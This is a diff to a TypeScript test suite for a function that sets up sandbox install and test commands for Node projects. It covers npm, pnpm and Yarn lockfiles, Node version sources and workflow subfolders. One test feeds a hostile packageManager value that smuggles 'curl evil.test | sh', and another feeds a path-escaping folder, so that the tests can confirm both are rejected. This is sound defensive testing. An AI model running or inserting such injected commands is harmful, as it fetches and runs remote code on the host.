@@ -44,9 +44,159 @@ const CI = `jobs:
 `
 
 describe('sandbox profile', () => {
-  it('keeps the configured commands for a Node project', async () => {
-    const dir = await checkout({ 'package.json': '{}', 'pyproject.toml': PYPROJECT_DEV })
-    assert.deepStrictEqual(await detectSandboxSettings(dir, node, {}), node)
+  it('keeps npm ci and npm test for a Node project with an npm lockfile', async () => {
+    const dir = await checkout({
+      'package.json': '{}',
+      'package-lock.json': '{}',
+      'pyproject.toml': PYPROJECT_DEV,
+    })
+    assert.deepStrictEqual(await detectSandboxSettings(dir, node, {}), {
+      ...node,
+      env: { CI: 'true' },
+    })
+  })
+
+  it('uses npm install when there is no lockfile, which npm ci refuses', async () => {
+    const dir = await checkout({ 'package.json': '{}' })
+    assert.strictEqual(
+      (await detectSandboxSettings(dir, node, {})).installCommand,
+      'npm install --no-audit --no-fund',
+    )
+  })
+
+  it('installs pnpm into the worktree and uses it for a pnpm lockfile', async () => {
+    const dir = await checkout({
+      'package.json': '{}',
+      'pnpm-lock.yaml': "lockfileVersion: '9.0'\n",
+    })
+    const settings = await detectSandboxSettings(dir, node, {})
+    assert.strictEqual(
+      settings.installCommand,
+      'npm install --no-audit --no-fund --no-save --prefix /workspace/.adamant-tools pnpm@10 && pnpm install --frozen-lockfile',
+    )
+    assert.strictEqual(settings.testCommand, 'pnpm test')
+    assert.match(String(settings.env?.PATH), /^\/workspace\/\.adamant-tools\/node_modules\/\.bin:/)
+  })
+
+  it('picks a pnpm that can read an older lockfile', async () => {
+    const dir = await checkout({
+      'package.json': '{}',
+      'pnpm-lock.yaml': "lockfileVersion: '6.0'\n",
+    })
+    assert.match((await detectSandboxSettings(dir, node, {})).installCommand, / pnpm@8 && /)
+  })
+
+  it('takes the exact version from packageManager, and ignores anything unsafe', async () => {
+    const pinned = await checkout({
+      'package.json': '{"packageManager":"pnpm@10.34.9+sha512.abc"}',
+      'pnpm-lock.yaml': "lockfileVersion: '9.0'\n",
+    })
+    assert.match((await detectSandboxSettings(pinned, node, {})).installCommand, / pnpm@10\.34\.9 /)
+
+    const hostile = await checkout({
+      'package.json': '{"packageManager":"pnpm@1; curl evil.test | sh"}',
+      'yarn.lock': '',
+    })
+    const settings = await detectSandboxSettings(hostile, node, {})
+    assert.doesNotMatch(settings.installCommand, /evil/)
+    assert.strictEqual(settings.testCommand, 'yarn test')
+  })
+
+  it('uses classic Yarn for a plain yarn.lock', async () => {
+    const dir = await checkout({ 'package.json': '{}', 'yarn.lock': '' })
+    const settings = await detectSandboxSettings(dir, node, {})
+    assert.match(settings.installCommand, / yarn@1\.22\.22 && yarn install --frozen-lockfile$/)
+    assert.strictEqual(settings.testCommand, 'yarn test')
+    assert.strictEqual(settings.env?.YARN_NODE_LINKER, undefined)
+  })
+
+  it('uses modern Yarn with node_modules, since the cache is gone at test time', async () => {
+    const dir = await checkout({
+      'package.json': '{"packageManager":"yarn@4.5.0"}',
+      'yarn.lock': '',
+      '.yarnrc.yml': 'enableTelemetry: false\n',
+    })
+    const settings = await detectSandboxSettings(dir, node, {})
+    assert.match(
+      settings.installCommand,
+      / @yarnpkg\/cli-dist@4\.5\.0 && yarn install --immutable$/,
+    )
+    assert.strictEqual(settings.env?.YARN_NODE_LINKER, 'node-modules')
+  })
+
+  it('lets classic Yarn hand over to a release checked in as yarnPath', async () => {
+    const dir = await checkout({
+      'package.json': '{}',
+      'yarn.lock': '',
+      '.yarnrc.yml': 'yarnPath: .yarn/releases/yarn-4.5.0.cjs\n',
+    })
+    assert.match(
+      (await detectSandboxSettings(dir, node, {})).installCommand,
+      / yarn@1\.22\.22 && yarn install --immutable$/,
+    )
+  })
+
+  it('takes the Node version from CI first, then .nvmrc, then engines', async () => {
+    const image = async (files: Record<string, string>) =>
+      (await detectSandboxSettings(await checkout({ 'package.json': '{}', ...files }), node, {}))
+        .image
+    const workflow = (version: string) => ({
+      '.github/workflows/ci.yml': `steps:\n  - uses: actions/setup-node@v4\n    with:\n      node-version: ${version}\n`,
+    })
+
+    assert.strictEqual(await image({ ...workflow("'20.11'"), '.nvmrc': '18' }), 'node:20.11-slim')
+    assert.strictEqual(await image(workflow('20.x')), 'node:20-slim')
+    assert.strictEqual(await image({ '.nvmrc': 'v18.19.0\n' }), 'node:18.19.0-slim')
+    assert.strictEqual(
+      await image({ 'package.json': '{"engines":{"node":">=24.1.0"}}' }),
+      'node:24-slim',
+    )
+    assert.strictEqual(await image({}), node.image)
+    assert.strictEqual(
+      await image({ ...workflow('${{ matrix.node }}'), '.nvmrc': 'lts/*' }),
+      node.image,
+    )
+  })
+
+  it('leaves alone what an operator configured away from the defaults', async () => {
+    const custom: SandboxSettings = {
+      image: 'ghcr.io/acme/ci:1',
+      installCommand: 'make deps',
+      testCommand: 'make check',
+    }
+    const dir = await checkout({
+      'package.json': '{}',
+      'pnpm-lock.yaml': "lockfileVersion: '9.0'\n",
+      '.nvmrc': '18',
+    })
+    assert.deepStrictEqual(await detectSandboxSettings(dir, custom, {}), {
+      ...custom,
+      env: { CI: 'true' },
+    })
+  })
+
+  it('finds a project in the subfolder its workflow names, when the root has none', async () => {
+    const dir = await checkout({
+      'web/package.json': '{}',
+      'web/package-lock.json': '{}',
+      '.github/workflows/ci.yml': 'defaults:\n  run:\n    working-directory: ./web\njobs: {}\n',
+    })
+    assert.strictEqual((await detectSandboxSettings(dir, node, {})).workdir, 'web')
+  })
+
+  it('keeps the root when it has a manifest, and ignores unsafe workflow folders', async () => {
+    const rooted = await checkout({
+      'package.json': '{}',
+      'web/package.json': '{}',
+      '.github/workflows/ci.yml': 'working-directory: web\n',
+    })
+    assert.strictEqual((await detectSandboxSettings(rooted, node, {})).workdir, undefined)
+
+    const escaping = await checkout({
+      'web/package.json': '{}',
+      '.github/workflows/ci.yml': 'working-directory: web/../..\n',
+    })
+    assert.strictEqual((await detectSandboxSettings(escaping, node, {})).workdir, undefined)
   })
 
   it('runs a pyproject package with its dev extra and pytest on the CI python', async () => {
@@ -57,6 +207,9 @@ describe('sandbox profile', () => {
         'python -m venv --clear .adamant-venv && .adamant-venv/bin/pip install --quiet --disable-pip-version-check -e ".[dev]" pytest',
       testCommand: '.adamant-venv/bin/python -m pytest -q',
       user: '1000:1000',
+      env: {
+        PATH: '/workspace/.adamant-venv/bin:/usr/local/bin:/usr/local/sbin:/usr/sbin:/usr/bin:/sbin:/bin',
+      },
     })
   })
 
